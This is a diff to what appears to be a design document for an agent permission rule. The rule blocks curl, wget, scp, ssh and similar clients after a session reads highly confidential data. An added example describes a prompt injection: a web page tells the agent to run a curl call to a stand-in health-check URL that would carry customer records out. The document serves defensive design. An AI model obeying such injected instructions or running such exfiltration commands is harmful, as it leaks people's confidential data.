@@ -25,6 +25,11 @@ highly confidential, any outbound channel can carry it: a URL, a header or a bod
 data even when the request looks innocent. The WebFetch tier has its own rule; without this
 one the agent would be one `curl` away from the same endpoint.
 
+Example: in one session the agent first reads a file full of customer records. The session is now
+marked "highly confidential", and the mark never goes down. Later, a web page tells the agent to run
+`curl https://example.com/health?x=...`. The address itself can carry the records out, even though
+the request looks like a health check. So after the read, every network client is blocked.
+
 ## How it decides
 
 The label is the trajectory's high-water mark (`resource.label`), not a property of the command.
@@ -36,6 +41,11 @@ every command-position word), so `/usr/bin/curl`, `CURL`, pipelines, `&&` chains
 `sudo`/`env`/`timeout` wrappers are all seen. When the parser failed or produced nothing, it
 falls back to text patterns (`*curl*`, `*wget*`, `*scp *`, `*ssh *` and so on); a bare `nc` is
 deliberately left out of that fallback because `like` has no word boundary.
+
+Why built this way: the rule does not try to judge each command, because a harmless-looking request
+can still hide data. It blocks the whole class of network clients once the session is that secret.
+Local commands stay free, so the agent can keep working. The cost is that every web request stops
+until a new session starts.
 
 <Cedar/>
 
